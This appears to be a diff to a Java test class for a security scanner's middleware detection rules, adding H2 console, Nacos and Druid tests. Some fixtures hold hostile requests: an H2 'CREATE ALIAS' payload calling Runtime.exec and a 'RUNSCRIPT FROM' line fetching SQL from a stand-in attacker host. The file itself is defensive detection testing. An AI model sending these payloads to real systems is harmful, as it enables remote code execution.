@@ -10,11 +10,27 @@ import static org.junit.jupiter.api.Assertions.assertNotNull;
 import static org.junit.jupiter.api.Assertions.assertTrue;
 
 /**
- * {@code rules/middleware.yaml} 的规则测试：Nacos / Druid / Jenkins / Elasticsearch / Arthas。
+ * {@code rules/middleware.yaml} 的规则测试：Nacos / Druid / Jenkins / Elasticsearch / H2 / Arthas。
  *
  * <p>引擎自身的行为（去重、排序、截断等）在 {@link RespCheckTest} 里验证。
  */
 class MiddlewareRuleTest {
+
+    private static final String[] RULE_IDS = {
+            "RC-NACOS-AUTH-BYPASS",
+            "RC-NACOS-DEFAULT-SECRET-KEY",
+            "RC-NACOS-AUTH-USERS-EXPOSED",
+            "RC-DRUID-CONSOLE-EXPOSED",
+            "RC-DRUID-JS-RCE",
+            "RC-DRUID-JDBC-DESERIALIZE",
+            "RC-JENKINS-SCRIPT-CONSOLE",
+            "RC-JENKINS-CLI-FILE-READ",
+            "RC-ELASTICSEARCH-EXPOSED",
+            "RC-ELASTICSEARCH-GROOVY-RCE",
+            "RC-H2-CONSOLE-EXPOSED",
+            "RC-H2-CONSOLE-RCE",
+            "RC-ARTHAS-EXPOSED",
+    };
 
     /** Nacos。 */
 
@@ -77,6 +93,17 @@ class MiddlewareRuleTest {
         assertEquals("response.body", findings.get(0).getTargets().get(0));
     }
 
+    @Test
+    void nacosUserListRuleIgnoresUsernameWithoutPassword() {
+        String response = "HTTP/1.1 200 OK\r\nContent-Type: application/json\r\n\r\n"
+                + "{\"username\":\"nacos\",\"nickname\":\"admin\"}";
+
+        ScanResult result = RespCheck.scan(null, response);
+
+        assertTrue(TestSupport.findingsOf(result, "RC-NACOS-AUTH-USERS-EXPOSED").isEmpty(),
+                "只有用户名没有口令哈希，不足以判定用户列表泄露");
+    }
+
     /** Druid。 */
 
     @Test
@@ -119,6 +146,17 @@ class MiddlewareRuleTest {
         ScanResult result = RespCheck.scan(request, null);
 
         assertFalse(TestSupport.findingsOf(result, "RC-DRUID-JS-RCE").isEmpty());
+    }
+
+    @Test
+    void druidJsRuleIgnoresPlainSamplerRequest() {
+        String request = "POST /druid/indexer/v1/sampler HTTP/1.1\r\nContent-Type: application/json\r\n\r\n"
+                + "{\"type\":\"time\",\"function\":\"function(v){return v;}\"}";
+
+        ScanResult result = RespCheck.scan(request, null);
+
+        assertTrue(TestSupport.findingsOf(result, "RC-DRUID-JS-RCE").isEmpty(),
+                "普通 sampler 请求不应命中 JS 沙箱绕过规则");
     }
 
     @Test
@@ -231,6 +269,64 @@ class MiddlewareRuleTest {
         assertEquals(1, TestSupport.findingsOf(result, "RC-ARTHAS-EXPOSED").size());
     }
 
+    /** H2 Database Console。 */
+
+    @Test
+    void matchesH2ConsolePath() {
+        String request = "GET /h2-console/ HTTP/1.1\r\nHost: demo.local\r\n\r\n";
+
+        ScanResult result = RespCheck.scan(request, null);
+
+        List<Finding> findings = TestSupport.findingsOf(result, "RC-H2-CONSOLE-EXPOSED");
+        assertEquals(1, findings.size());
+        assertEquals("request.headers", findings.get(0).getTargets().get(0));
+    }
+
+    @Test
+    void matchesH2ConsoleCreateAliasExec() {
+        String request = "POST /h2-console/login.do?jsessionid=abc HTTP/1.1\r\nHost: demo.local\r\n"
+                + "Content-Type: application/x-www-form-urlencoded\r\n\r\n"
+                + "script=CREATE ALIAS EXE AS $$Runtime.getRuntime().exec('id')$$;";
+
+        ScanResult result = RespCheck.scan(request, null);
+
+        List<Finding> findings = TestSupport.findingsOf(result, "RC-H2-CONSOLE-RCE");
+        assertFalse(findings.isEmpty());
+        assertEquals("request.body", findings.get(0).getTargets().get(0));
+    }
+
+    @Test
+    void matchesH2ConsoleRunScript() {
+        String request = "POST /h2-console/login.do HTTP/1.1\r\nHost: demo.local\r\n"
+                + "Content-Type: application/x-www-form-urlencoded\r\n\r\n"
+                + "script=INIT=RUNSCRIPT FROM 'http://evil.example/x.sql';";
+
+        ScanResult result = RespCheck.scan(request, null);
+
+        assertFalse(TestSupport.findingsOf(result, "RC-H2-CONSOLE-RCE").isEmpty());
+    }
+
+    @Test
+    void h2ConsoleRceRuleIgnoresOrdinarySql() {
+        String request = "POST /h2-console/login.do HTTP/1.1\r\nHost: demo.local\r\n"
+                + "Content-Type: application/x-www-form-urlencoded\r\n\r\n"
+                + "script=SELECT COUNT(*) FROM CUSTOMER;";
+
+        ScanResult result = RespCheck.scan(request, null);
+
+        assertTrue(TestSupport.findingsOf(result, "RC-H2-CONSOLE-RCE").isEmpty(),
+                "普通 SQL 不应命中命令执行规则");
+    }
+
+    /** 误报回归。 */
+
+    @Test
+    void ordinaryTrafficTriggersNoRule() {
+        ScanResult result = TestSupport.scanOrdinaryTraffic();
+
+        TestSupport.assertNoneMatched(result, RULE_IDS);
+    }
+
     /** 元数据。 */
 
     @Test
@@ -260,5 +356,19 @@ class MiddlewareRuleTest {
 
         assertNotNull(rule);
         assertTrue(rule.getTags().contains("cve:CVE-2024-23897"), rule.getTags().toString());
+    }
+
+    @Test
+    void h2ConsoleRceRuleCarriesCveTag() {
+        Rule rule = TestSupport.loadRule("RC-H2-CONSOLE-RCE");
+
+        assertNotNull(rule);
+        assertEquals(Rule.Severity.CRITICAL, rule.getSeverity());
+        assertTrue(rule.getTags().contains("cve:CVE-2021-42392"), rule.getTags().toString());
+    }
+
+    @Test
+    void everyRuleCarriesProductTagAndDescription() {
+        TestSupport.assertProductMetadataPresent(RULE_IDS);
     }
 }
